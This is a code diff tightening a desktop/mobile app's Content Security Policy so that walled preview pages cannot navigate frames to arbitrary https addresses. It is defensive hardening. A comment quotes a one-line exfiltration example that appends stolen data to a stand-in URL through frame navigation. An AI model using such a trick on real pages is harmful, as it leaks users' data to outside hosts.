@@ -44,6 +44,12 @@ export function buildAppCsp(opts: { workbench?: boolean; wallOrigin?: string; ca
   // The UI workbench (a browser page with a fake backend, never shipped) frames the Office editor from, and fetches its sample
   // documents from, a local practice server on a changing port. Nothing in the real app does this (it uses the office: scheme).
   const workbenchHosts = opts.workbench ? ' http://127.0.0.1:* http://localhost:*' : '';
+  // WHY no `https:` once a wall origin is named (review 3, finding 3): a walled page can move its OWN frame, and a browser checks that move
+  // against this list. With `https:` here a hostile page could send what it read to any web address (`location = 'https://x/?' + data`);
+  // proven in a real browser by scripts/wall-remote-check.cjs. A phone browser with the wall up frames nothing from the web in the app's own
+  // page (previews and pages are walled documents, whose nested frames follow THEIR policy), so nothing a person sees is lost.
+  // Without a wall origin (workbench, the Android bundled page, a phone with no wall) in-page frames still need `https:` for previews' embeds.
+  const webFrames = opts.wallOrigin ? '' : ' https:';
   return [
     "default-src 'self'",
     // See the long note above: inline + eval + https because srcdoc frames inherit this list.
@@ -57,7 +63,7 @@ export function buildAppCsp(opts: { workbench?: boolean; wallOrigin?: string; ca
     `connect-src 'self' file: data: blob: theme-asset: ws: wss: ${API_HOSTS.join(' ')}${workbenchHosts}`,
     // about:srcdoc frames (previews, pages) are always allowed; office: is the document editor; https: for embeds in previews.
     // ycwall: is the walled-off address pages and HTML previews load from (task 18), like office: for the editor.
-    `frame-src 'self' office: ycwall: blob: https:${wall}${workbenchHosts}`,
+    `frame-src 'self' office: ycwall: blob:${webFrames}${wall}${workbenchHosts}`,
     "worker-src 'self' blob:",
     "object-src 'none'",
     // No <form> may post anywhere (inherited by previews, which also set their own).
